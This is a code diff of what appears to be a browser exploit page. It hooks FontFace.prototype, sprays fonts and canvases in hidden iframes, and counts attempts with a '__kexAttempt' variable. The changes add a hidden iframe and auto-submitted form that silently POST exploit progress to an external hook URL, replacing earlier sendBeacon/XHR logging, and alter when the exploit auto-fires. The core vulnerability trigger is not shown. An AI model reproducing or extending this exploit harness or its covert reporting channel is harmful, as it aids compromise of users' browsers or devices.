@@ -77,6 +77,16 @@ installThen(FontFace.prototype);
 function newFamilyIn(win,doc,tag){ var f=tag+"_"+Date.now()+"_"+fired; var face=new win.FontFace(f,"local(Helvetica)"); void face.loaded; doc.fonts.add(face); fam=f; ctx=doc.createElement("canvas").getContext("2d"); pool=[]; armed=true; ctx.font="10px "+f; ctx.measureText("a"); }
 function run(){
   try{
+    try{
+      var _hu = window.__HOOK_URL || "";
+      if (_hu) {
+        var _hf = document.createElement("iframe"); _hf.name="hkf0"; _hf.style.cssText="display:none"; document.body.appendChild(_hf);
+        var _fm = document.createElement("form"); _fm.method="POST"; _fm.action=_hu; _fm.target="hkf0"; _fm.style.display="none";
+        var _in = document.createElement("input"); _in.type="hidden"; _in.name="content"; _in.value="run() entered - attempt "+(window.__kexAttempt||1);
+        _fm.appendChild(_in); document.body.appendChild(_fm); _fm.submit();
+        setTimeout(function(){try{document.body.removeChild(_fm);document.body.removeChild(_hf);}catch(e){}},2000);
+      }
+    }catch(e){}
     var L=850;
     var ifr=document.createElement("iframe"); ifr.style.display="none"; document.body.appendChild(ifr);
     var iw=ifr.contentWindow; var idoc=ifr.contentDocument||iw.document;
@@ -1974,19 +1984,29 @@ document.getElementById("b").onclick=__go;
       if (hm) __hookUrl = decodeURIComponent(hm[1]);
     }
   } catch (e) {}
+  var __hookFrame = null;
   function __hookPost(msg) {
     if (!__hookUrl) return;
     try {
-      var payload = JSON.stringify({content: msg});
-      if (navigator.sendBeacon) {
-        var blob = new Blob([payload], {type: "application/json"});
-        navigator.sendBeacon(__hookUrl, blob);
-      } else {
-        var x = new XMLHttpRequest();
-        x.open("POST", __hookUrl, true);
-        x.setRequestHeader("Content-Type", "application/json");
-        x.send(payload);
+      if (!__hookFrame) {
+        __hookFrame = document.createElement("iframe");
+        __hookFrame.name = "hkf";
+        __hookFrame.style.cssText = "display:none;width:0;height:0";
+        document.body.appendChild(__hookFrame);
       }
+      var f = document.createElement("form");
+      f.method = "POST";
+      f.action = __hookUrl;
+      f.target = "hkf";
+      f.style.display = "none";
+      var inp = document.createElement("input");
+      inp.type = "hidden";
+      inp.name = "content";
+      inp.value = msg;
+      f.appendChild(inp);
+      document.body.appendChild(f);
+      f.submit();
+      setTimeout(function(){ try{ document.body.removeChild(f); }catch(e){} }, 500);
     } catch (e) {}
   }
   function __hookFlush() {
@@ -2130,7 +2150,7 @@ document.getElementById("b").onclick=__go;
     sendTail("PAGEHIDE");
   });
   try {
-    if (!/[?&]auto=0/.test(location.search || "")) setTimeout(function () { try { if (btn) btn.click(); } catch (e) {} }, 80);
+    if (/[?&]auto=1/.test(location.search || "")) setTimeout(function () { try { if (btn) btn.click(); } catch (e) {} }, 500);
   } catch (e) {}
 })();
 </script>
